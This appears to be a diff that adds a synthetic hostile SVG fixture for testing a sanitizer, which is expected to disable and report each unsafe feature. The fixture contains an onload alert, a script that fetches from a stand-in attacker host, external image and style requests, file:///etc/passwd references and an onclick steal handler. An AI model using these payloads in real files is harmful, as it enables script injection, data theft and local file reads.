@@ -1,0 +1,17 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- Synthetic hostile SVG: every unsafe feature must be disabled and reported, the geometry kept. -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"
+     width="50mm" height="30mm" viewBox="0 0 50 30" onload="alert('x')">
+  <script type="text/javascript">fetch('https://attacker.invalid/steal')</script>
+  <defs>
+    <linearGradient id="g1"><stop offset="0" stop-color="red"/><stop offset="1" stop-color="blue"/></linearGradient>
+    <path id="curve" d="M 5 25 L 45 25"/>
+  </defs>
+  <image x="0" y="0" width="10" height="10" xlink:href="https://attacker.invalid/pixel.png"/>
+  <image x="10" y="0" width="10" height="10" href="file:///etc/passwd"/>
+  <use xlink:href="file:///home/user/secret.svg#part"/>
+  <rect x="2" y="2" width="46" height="26" fill="url(#g1)" stroke="black" onclick="steal()"/>
+  <rect x="5" y="5" width="10" height="5" style="fill:url(https://attacker.invalid/x.svg#p)"/>
+  <text x="5" y="20"><textPath xlink:href="#curve">ALONG THE PATH</textPath></text>
+  <text x="5" y="15">PLAIN</text>
+</svg>
